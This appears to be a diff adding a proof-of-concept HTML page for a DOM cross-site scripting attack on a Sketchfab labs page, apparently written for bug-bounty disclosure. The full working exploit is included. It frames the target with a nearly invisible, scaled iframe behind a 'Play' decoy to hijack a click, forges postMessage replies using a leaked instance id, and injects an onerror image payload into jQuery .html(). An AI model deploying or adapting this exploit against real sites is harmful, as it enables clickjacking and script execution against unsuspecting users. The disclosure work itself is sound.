@@ -1,0 +1,44 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>i8756 labs screenshots XSS PoC</title>
+<!-- DOM XSS on https://labs.sketchfab.com/experiments/screenshots/ . alert(document.domain) only, no data read.
+ 1. this page frames the labs page (own public model eee0a56569154045b6cc0ebe53541aca); its viewer iframe is then replaced by the listener doc
+ 2. one click on the "Play" decoy lands on the labs "Post processing" checkbox (visible mode: click the real checkbox)
+ 3. labs posts api.request (carries the random instanceId) with targetOrigin '*'; the listener reads the id and forges api.event viewerready + api.request.result for getSceneGraph
+ 4. SceneUIView.js renders node.type into jQuery .html() -> alert(document.domain) inside labs.sketchfab.com
+ ?wait=ms time for the viewer to load (default 45000)   ?show=1 show the labs page unmodified (click its Post processing checkbox yourself) -->
+<style>body{margin:0;font:15px sans-serif}#l{margin:0;height:150px;overflow:auto;font:11px monospace;white-space:pre-wrap}
+#box{position:relative;width:1200px;height:740px;overflow:hidden}#f{border:0;width:1200px;height:740px;position:absolute;left:0;top:0}
+#go{display:none;position:absolute;left:0;top:0;width:200px;height:60px;background:#234;color:#fff;font-size:22px;line-height:60px;text-align:center;border-radius:8px;pointer-events:none;z-index:2}</style>
+<pre id="l"></pre><div id="box"><div id="go">Play</div></div>
+<script>
+var P=new URLSearchParams(location.search), UID='eee0a56569154045b6cc0ebe53541aca';
+if(window.top===window){
+  var T0=performance.now(), L=document.getElementById('l');
+  var log=function(s){L.textContent+=((performance.now()-T0)/1000).toFixed(2)+' '+s+'\n'};
+  addEventListener('message',function(e){if(e.origin===location.origin&&e.data&&e.data.log)log(e.data.log)});
+  var f=document.createElement('iframe'); f.id='f';
+  if(!P.get('show')) f.style.opacity='0.01';
+  f.src='https://labs.sketchfab.com/experiments/screenshots/#model/'+UID;
+  document.getElementById('box').appendChild(f); log('labs page framed, model '+UID);
+  setTimeout(function(){
+    f.contentWindow.frames[0].location=location.origin+location.pathname+'?listen=1';
+    log('nested viewer frame navigated to the listener');
+    if(!P.get('show')){ // put the labs "Post processing" checkbox (837,365) under the decoy button
+      f.style.transformOrigin='0 0'; f.style.transform='scale(16) translate(-831px,-363px)';
+      var b=document.getElementById('box'); b.style.width='200px'; b.style.height='60px';
+      document.getElementById('go').style.display='block';
+    }
+  },+(P.get('wait')||45000));
+}else{
+  document.body.textContent='';
+  var say=function(s){window.top.postMessage({log:s},location.origin)}; say('listener loaded');
+  var node={type:'"><img src=x onerror="if(!window.q){q=1;alert(document.domain)}"><i x="',instanceID:1,name:'n',children:[]}, sent=0;
+  addEventListener('message',function(e){
+    var d=e.data; if(e.source!==parent||!d||!d.type)return;
+    say('from '+e.origin+': '+JSON.stringify(d));
+    if(d.type!=='api.request')return;
+    if(!sent){sent=1; parent.postMessage({type:'api.event',instanceId:d.instanceId,results:['viewerready']},'*'); say('forged viewerready with leaked id '+d.instanceId)}
+    if(d.member==='getSceneGraph'){parent.postMessage({type:'api.request.result',instanceId:d.instanceId,requestId:d.requestId,results:[null,node]},'*'); say('forged getSceneGraph result')}
+  });
+}
+</script>
